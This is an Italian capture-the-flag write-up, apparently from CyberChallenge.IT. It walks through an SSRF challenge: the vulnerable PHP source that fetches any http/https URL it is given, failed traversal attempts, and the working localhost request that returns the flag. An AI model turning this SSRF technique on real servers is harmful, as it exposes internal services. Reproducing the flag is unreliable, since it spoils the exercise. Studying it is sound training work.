@@ -1,0 +1,44 @@
+Mi trovo davanti ad una pagina dove posso mettere un url, provo ovviamente con un pingback e riesco a farmi una richiesta, quindi penso che da li si possa fare SSRF.
+A questo punto guardo il sorgente e la gestione degli url:
+
+ <?php
+if(isset($_GET['source'])){
+    highlight_file(__FILE__);
+    return;
+}
+
+header("Content-Security-Policy: default-src 'none'; style-src cdnjs.cloudflare.com");
+if(isset($_GET['url']) && !is_array($_GET['url'])){
+    $url = $_GET['url'];
+    if (filter_var($url, FILTER_VALIDATE_URL) === FALSE) {
+        die('Not a valid URL');
+    }
+    $parsed = parse_url($url);
+    if (!in_array($parsed['scheme'], ['http','https'])){
+        die('Not a valid URL');
+    }
+    echo file_get_contents($url);
+    return;
+}
+
+?>
+
+Vedo che il mio deve essere un url conforme allo standard http, so che la mia flag si trova in /get_flag.php.
+
+Provando a chiedergli di andare a vedere sui suoi stessi file vedo che mi da errore:
+
+http://ssrf1.challs.cyberchallenge.it/../get_flag.php --> Warning: file_get_contents(http://ssrf1.challs.cyberchallenge.it/../get_flag.php): failed to open stream: HTTP request failed! HTTP/1.0 400 Bad Request in /var/www/html/index.php on line 17
+
+Provando a chiedergli la stessa cosa ma passando allo script l'url ottengo lo stesso risultato:
+
+http://ssrf1.challs.cyberchallenge.it/?url=../../../get_flag.php --> Not a valid url
+
+
+Provando a chiedergli invece di andare direttamente a /get_flag.php mi dice questo:
+
+http://ssrf1.challs.cyberchallenge.it/get_flag.php --> Only localhost allowed.
+
+
+Allora gli chiedo di cercare in localhost il file e ottengo la flag:
+
+http://localhost/get_flag.php --> CCIT{62bf84f45755b66ae8f57e7ac93199cf}
